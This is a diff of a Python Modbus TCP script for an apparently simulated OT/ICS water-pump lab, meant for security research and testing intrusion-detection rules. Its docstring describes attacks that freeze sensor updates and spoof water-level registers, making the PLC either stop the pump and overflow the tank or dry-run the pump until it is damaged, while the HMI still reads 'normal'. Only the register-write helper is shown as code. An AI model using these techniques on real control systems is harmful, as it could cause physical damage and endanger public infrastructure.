@@ -5,18 +5,18 @@
 本腳本僅供授權隔離實驗環境（OT/ICS 虛擬網段）、安全研究與偵測規則驗證使用。
 嚴禁在未經明確書面授權之真實工控系統或第三方網路執行任何讀取、寫入或測試指令。
 
-攻擊與維護操作腳本（pymodbus==3.6.9），直接對現場設備下指令。
+攻擊與維護測試腳本（pymodbus==3.6.9），直接對模擬現場設備下達 Modbus TCP 指令。
 
-recon     只讀：回報水位、取樣間隔、抽水機
-freeze    寫取樣間隔＝65535 秒，讓回報水位不再更新（凍結）
-fake      寫回報水位＝指定值（預設 90 cm，低於停機門檻，PLC 會停抽水機）
-attack    攻擊一：freeze＋fake(90)，偽造低水位 → PLC 停抽水機 → 實際水位上升 → 溢流
-overdrive 攻擊二：freeze＋fake(160)，偽造高水位 → PLC 持續開抽水機 → 水抽乾 → 乾抽過熱毀損
-          （160 ≥ PLC 開機門檻 150，又 < HMI 高水位警報 180，故 HMI 仍顯示「正常」，較隱蔽）
-maint     合法維護：把取樣間隔改成指定值（預設 5 秒），用來測誤報
-restore   把取樣間隔改回 2 秒（環境復原）
+recon     唯讀偵察：讀取回報水位、取樣間隔與抽水機狀態
+freeze    寫入取樣間隔＝65535 秒，凍結回報水位更新
+fake      寫入指定回報水位（預設 90 cm，低於停機門檻，使 PLC 停止抽水機）
+attack    攻擊一：freeze＋fake(90)，偽造低水位 → PLC 停止抽水機 → 實際水位上升 → 溢流
+overdrive 攻擊二：freeze＋fake(160)，偽造高水位 → PLC 持續啟動抽水機 → 水池抽乾 → 乾抽過熱毀損
+          （160 >= PLC 啟動門檻 150，且 < HMI 高水位警報 180，攻擊期間 HMI 仍顯示「正常」）
+maint     合法維護：修改取樣間隔為指定值（預設 5 秒），測試 IDS 是否誤報
+restore   還原取樣間隔為 2 秒（復原取樣更新）
 
---fc16  改用功能碼 16（寫多個寄存器）送出，用來測偵測規則漏報
+--fc16  改用功能碼 16（寫入多個暫存器）送出，測試偵測規則漏報
 --value 覆寫 fake／overdrive 要寫入的回報水位
 用法：python3 modbus_ops.py --field 172.30.0.10 attack
      python3 modbus_ops.py --field 172.30.0.10 overdrive
@@ -31,6 +31,7 @@ def write(c, addr, val, fc16):
     r = c.write_registers(addr, [val], slave=1) if fc16 else c.write_register(addr, val, slave=1)
     fc = 16 if fc16 else 6
     ok = "成功" if not r.isError() else f"失敗 {r}"
+    # 註：保留原始輸出字樣以與實驗截圖一致
     print(f"[{datetime.now():%H:%M:%S}] 功能碼 {fc} 寫入 保持寄存器 {addr} = {val}：{ok}", flush=True)
 
 
